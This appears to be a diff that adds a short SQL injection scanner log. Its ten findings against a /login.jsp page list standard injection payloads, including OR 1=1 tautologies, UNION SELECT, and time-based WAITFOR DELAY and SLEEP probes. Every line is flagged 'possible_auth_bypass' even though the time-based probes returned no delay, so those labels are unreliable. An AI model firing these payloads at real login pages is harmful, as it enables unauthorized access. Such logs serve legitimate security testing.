@@ -1,0 +1,10 @@
+[FINDING] target=/login.jsp payload=\' http=200 time=0.399260 indicator=possible_auth_bypass
+[FINDING] target=/login.jsp payload=\'\ OR\ \'1\'=\'1 http=200 time=0.384974 indicator=possible_auth_bypass
+[FINDING] target=/login.jsp payload=\'\ OR\ \'1\'=\'1\'\ -- http=200 time=0.371325 indicator=possible_auth_bypass
+[FINDING] target=/login.jsp payload=\"\ OR\ \"1\"=\"1 http=200 time=0.483686 indicator=possible_auth_bypass
+[FINDING] target=/login.jsp payload=\'\ UNION\ SELECT\ NULL-- http=200 time=0.364428 indicator=possible_auth_bypass
+[FINDING] target=/login.jsp payload=\'\ AND\ 1=1-- http=200 time=0.380900 indicator=possible_auth_bypass
+[FINDING] target=/login.jsp payload=\'\ AND\ 1=2-- http=200 time=0.363449 indicator=possible_auth_bypass
+[FINDING] target=/login.jsp payload=1\'\ ORDER\ BY\ 1-- http=200 time=0.413570 indicator=possible_auth_bypass
+[FINDING] target=/login.jsp payload=\'\;\ WAITFOR\ DELAY\ \'0:0:5\'-- http=200 time=0.487825 indicator=possible_auth_bypass
+[FINDING] target=/login.jsp payload=\'\ OR\ SLEEP\(5\)-- http=200 time=0.389207 indicator=possible_auth_bypass
